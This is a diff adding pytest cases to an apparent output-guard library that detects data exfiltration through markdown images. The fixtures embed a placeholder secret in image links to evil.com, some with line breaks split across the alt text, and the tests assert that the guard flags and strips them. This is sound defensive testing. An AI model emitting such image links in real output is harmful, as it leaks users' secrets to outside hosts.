@@ -255,3 +255,25 @@ def test_fuzz_stream_index_error_does_not_quote_the_value():
     with pytest.raises(ValueError) as err:
         _from_sse(body)
     assert "sk-A" not in str(err.value)
+
+
+# -- 0.19.0 release review: CRLF inside alt text, a scheme-only image URL
+
+
+@pytest.mark.parametrize("nl", ["\r\n", "\n", "\r"], ids=["crlf", "lf", "cr"])
+def test_image_alt_text_spanning_one_line_break_is_still_an_image(nl):
+    text = f"Summary:{nl}![status{nl}icon](//evil.com/p?d=SECRET){nl}"
+    result = OutputGuard.default().process(text)
+    assert result.violations
+    assert "SECRET" not in result.text
+
+
+def test_reference_image_with_a_crlf_in_its_label_is_still_found():
+    assert _md_images("![a\r\nb]\r\n\r\n[a\r\nb]: //evil.com/x")[1]
+
+
+def test_scheme_only_image_url_does_not_rewrite_other_links():
+    text = "Docs: https://ok.com/a and https://ok.com/b ![x](https:[y])"
+    validator = ExfilLinkValidator(allowed_hosts=["ok.com"])
+    assert "https://ok.com/a" in validator.sanitize(text)
+    assert validator.check(text)
